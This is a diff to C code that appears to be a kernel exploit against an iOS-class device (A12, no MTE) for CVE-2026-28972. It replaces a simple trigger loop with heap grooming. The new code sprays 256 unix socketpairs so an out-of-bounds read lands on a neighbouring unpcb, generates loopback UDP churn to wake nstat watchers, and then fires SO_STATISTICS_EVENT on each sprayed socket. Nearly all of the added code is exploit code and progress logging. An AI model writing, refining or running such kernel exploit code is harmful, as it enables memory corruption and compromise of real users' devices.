@@ -787,22 +787,45 @@ static void ipv6_recon(void)
         while ((dr = recv(rx, db, sizeof(db), MSG_DONTWAIT)) > 0) drained++;
         printf("[i] ipv6: drained %d stale datagrams\n", drained);
     }
-    // CVE-2026-28972 type confusion: no MTE on A12, loop several events
+    // CVE-2026-28972 type confusion: spray unpzone so the OOB read at
+    // inpcb+0x230 lands on a live neighbor unpcb, then fire on each.
+    // A12 has no MTE -> bogus locus may survive and reach nstat walk.
 #ifndef SO_STATISTICS_EVENT
 #define SO_STATISTICS_EVENT 0x1123
 #endif
-    for (int64_t ev = 1; ev <= 8; ev++) {
-        int sv[2];
-        if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) < 0) {
-            printf("[i] 28972: socketpair errno=%d\n", errno); break;
-        }
-        printf("[i] 28972: firing SO_STATISTICS_EVENT ev=%lld...\n", ev);
-        int r = setsockopt(sv[0], SOL_SOCKET, SO_STATISTICS_EVENT, &ev, sizeof(ev));
-        int e = errno;
-        printf("[i] 28972: ev=%lld survived r=%d errno=%d\n", ev, r, e);
-        close(sv[0]); close(sv[1]);
-        usleep(100000);
+    // wake nstat watchers: some UDP/TCP churn first
+    {
+        int w = socket(AF_INET, SOCK_DGRAM, 0);
+        struct sockaddr_in wa = {0};
+        wa.sin_family = AF_INET; wa.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+        wa.sin_port = htons(45680);
+        bind(w, (struct sockaddr *)&wa, sizeof(wa));
+        for (int i = 0; i < 64; i++)
+            sendto(w, "w", 1, 0, (struct sockaddr *)&wa, sizeof(wa));
+        char tmp[64]; recv(w, tmp, sizeof(tmp), MSG_DONTWAIT);
+        close(w);
+        printf("[i] 28972: nstat wake churn done\n");
     }
+    // spray: keep many unpcb allocations alive, then trigger+close each
+    enum { NSPRAY = 256 };
+    int (*spray)[2] = malloc(NSPRAY * 2 * sizeof(int));
+    int ns = 0;
+    for (int i = 0; i < NSPRAY; i++) {
+        if (socketpair(AF_UNIX, SOCK_STREAM, 0, spray[i]) == 0) ns++;
+        else break;
+    }
+    printf("[i] 28972: sprayed %d unix socketpairs\n", ns);
+    for (int i = 0; i < ns; i++) {
+        int64_t ev = 1;
+        setsockopt(spray[i][0], SOL_SOCKET, SO_STATISTICS_EVENT, &ev, sizeof(ev));
+        if ((i & 31) == 0) printf("[i] 28972: fired %d/%d\n", i, ns);
+    }
+    printf("[i] 28972: all fired, closing spray...\n");
+    for (int i = 0; i < ns; i++) {
+        close(spray[i][0]); close(spray[i][1]);
+    }
+    free(spray);
+    printf("[i] 28972: spray done, kernel alive\n");
     printf("[i] ipv6: all sweeps done\n");
     close(tx);
     close(rx);
